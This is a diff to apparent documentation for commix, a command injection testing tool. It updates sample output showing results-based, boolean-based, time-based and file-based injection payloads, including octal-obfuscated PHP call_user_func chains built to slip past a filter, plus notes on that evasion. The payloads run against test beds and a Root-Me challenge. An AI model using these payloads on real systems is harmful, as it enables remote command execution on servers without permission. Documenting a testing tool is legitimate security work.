@@ -313,28 +313,23 @@ python commix.py --url="http://commix-testbed/scenarios/cookie/cookie(classic).p
 parameter is injectable via all four techniques:
 
 ```text
-Identified the following injection point with a total of 58 HTTP(S) requests:
-Parameter: addr (GET)
+Identified the following injection point(s) with a total of 53 HTTP(S) requests:
+Parameter: addr (Cookie)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: 127.0.0.1;echo DDKZJD$((7+44))$(echo DDKZJD)DDKZJD;
+ * Payload: 127.0.0.1;echo DNNYBR$((43+26))$(echo DNNYBR)DNNYBR;
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: 127.0.0.1&&RNV="$(echo WKNWNY)"&&[ ${#RNV} -eq 6 ]&&:
+ * Payload: 127.0.0.1;NLZ="$(echo XIRYAB)";[ ${#NLZ} -eq 6 ];
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: 127.0.0.1&sleep 0 &&RNV=$(echo LXTHYW)&&RNV1=${#RNV}&&[ 6 -eq $RNV1 ]&&sleep 5&&:
+ * Payload: 127.0.0.1;NLZ=$(echo QEWTAJ);NLZ1=${#NLZ};sleep $((5*(6==$NLZ1)));
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: 127.0.0.1&&echo PBLMZA >/var/www/commix-testbed.com/public_html/PBLMZA.txt&&:
-[23:04:58] [info] Fetching the target environment.
-Web application technology: 'Apache 2.4.7, PHP 5.5.9'
-Command shell type: 'POSIX'
-[23:04:58] [info] Executing operating system command: 'id'.
-Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+ * Payload: 127.0.0.1;echo YJUPNQ >/var/www/html/YJUPNQ.txt;
 ```
 
 ---
@@ -754,28 +749,23 @@ being reachable for automated testing):** left unrestricted, only results-based 
 injection point sits inside a quoted context no other technique's payload accounts for:
 
 ```text
-Identified the following injection point with a total of 140 HTTP(S) requests:
+Identified the following injection point(s) with a total of 155 HTTP(S) requests:
 Parameter: input (POST)
  * Technique: Results-based
  * Type: Classic command injection
- * Payload: test＇;echo LVROQI$(echo LVROQI)LVROQI;＇
+ * Payload: test＇;echo OYOLEW$(echo OYOLEW)OYOLEW;＇
 
  * Technique: Boolean-based
  * Type: Blind command injection
- * Payload: test＇&&TWJ="$(echo PXXOAX)"&&[ ${#TWJ} -eq 6 ]&&:＇
+ * Payload: test＇&&OTO="$(echo YYATMB)"&&[ ${#OTO} -eq 6 ]&&:＇
 
  * Technique: Time-based
  * Type: Blind command injection
- * Payload: test＇&sleep 0 &&TWJ=$(echo AJJFYI)&&TWJ1=${#TWJ}&&[ 6 -eq $TWJ1 ]&&sleep 5&&:＇
+ * Payload: test＇&&sleep $((5*(26940==$(echo 26940))))&&:＇
 
  * Technique: File-based
  * Type: Blind command injection
- * Payload: HOT＇&&echo BALCPK >/var/www/html/BALCPK.txt&&:＇
-[19:39:13] [info] Fetching the target environment.
-Web application technology: 'Apache 2.4.7, PY'
-Command shell type: 'POSIX'
-[19:39:13] [info] Executing operating system command: 'id'.
-Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
+ * Payload: GOB＇&&echo QHIKLX >/var/www/html/QHIKLX.txt&&:＇
 ```
 
 > [!NOTE]
@@ -896,23 +886,24 @@ of the challenge's filter, the live Root-Me target sitting behind its own anti-a
 door):**
 
 ```text
-Identified the following injection point with a total of 55 HTTP(S) requests:
+Identified the following injection point(s) with a total of 58 HTTP(S) requests:
 Parameter: code (GET)
  * Technique: Results-based
  * Type: Classic code injection
- * Payload: ___.($_1="\143\141\154\154_\165\163\145\162_\146\165\156\143")&&$_1("\160\162\151\156\164\146","\045\163",`\145\143\150\157 \120\114\125\113\110\123`.`\145\143\150\157 $((68+43))`.`\145\143\150\157 \120\114\125\113\110\123`.`\145\143\150\157 \120\114\125\113\110\123`);
+ * Payload: ___.[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\160\162\151\156\164\146","\045\163",`\145\143\150\157 \131\106\112\126\130\123`.`\145\143\150\157 $((43+89))`.`\145\143\150\157 \131\106\112\126\130\123`.`\145\143\150\157 \131\106\112\126\130\123`)][1];;
 
  * Technique: Boolean-based
  * Type: Blind code injection
- * Payload: ___.(([$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\163\164\162\154\145\156",[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\162\164\162\151\155",`\145\143\150\157 \117\122\125\101\113\105`)][1])][1]==6)?"":9256)
+ * Payload: ___.(([$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\163\164\162\154\145\156",[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\162\164\162\151\155",`\145\143\150\157 \130\117\116\125\112\122`)][1])][1]==6)?"":9256)
 
  * Technique: Time-based
  * Type: Blind code injection
- * Payload: ___.($_1="\143\141\154\154_\165\163\145\162_\146\165\156\143")&&$_1("\163\154\145\145\160",5*(6==[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\163\164\162\154\145\156",[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\162\164\162\151\155",`\145\143\150\157 \126\112\123\103\132\101`)][1])][1]))
+ * Payload: ___.[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\163\154\145\145\160",5*(6==[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\163\164\162\154\145\156",[$_1="\143\141\154\154_\165\163\145\162_\146\165\156\143",$_1("\162\164\162\151\155",`\145\143\150\157 \103\112\124\110\116\130`)][1])][1]))][1]
 
  * Technique: File-based
  * Type: Blind code injection
- * Payload: ___.`\145\143\150\157 \123\107\121\113\116\101 >/\166\141\162/\167\167\167/\150\164\155\154/\123\107\121\113\116\101.\164\170\164`
+ * Payload: ___.`\145\143\150\157 \127\113\115\131\111\124 >/\166\141\162/\167\167\167/\150\164\155\154/\127\113\115\131\111\124.\164\170\164`
+[17:04:39]
 [19:50:04] [info] Fetching the target environment.
 Web application technology: 'Apache 2.4.7, PHP 5.5.9'
 Command shell type: 'POSIX'
@@ -929,10 +920,11 @@ Execution output: 'uid=33(www-data) gid=33(www-data) groups=33(www-data)'
 > - Results-based, boolean-based and time-based all confirm and extract correctly. Boolean-based and
 >   time-based both read a length back through `strlen(rtrim(...))` - a value `call_user_func` has
 >   to answer with exactly, not merely succeed at, since it feeds a comparison rather than running
->   for its own sake. Hiding it behind `&&` the way an execution function is hidden throws that value
->   away (`&&` answers only true or false, never either side's own value), silently comparing "did the
->   call succeed" against every candidate length at once - `[$_1=name,$_1(args)][1]` is used there
->   instead, an array literal built and indexed so the second element is the call's own answer.
+>   for its own sake. Every hidden call is written the same way for that reason:
+>   `[$_1=name,$_1(args)][1]`, an array literal built and indexed so the second element is the call's
+>   own answer. A sequencing operator in its place would answer only true or false, never either
+>   side's own value - silently comparing "did the call succeed" against every candidate length at
+>   once - and would be one more character for a filter to strip besides.
 > - Boolean-based's own false answer is a fixed, letter-free value in place of `exit()` - not a fatal
 >   error where `exit()` would have been, which answers with an HTTP 500 that commix's own request
 >   layer reads as the request having failed, never handing the oracle a page to compare either way.
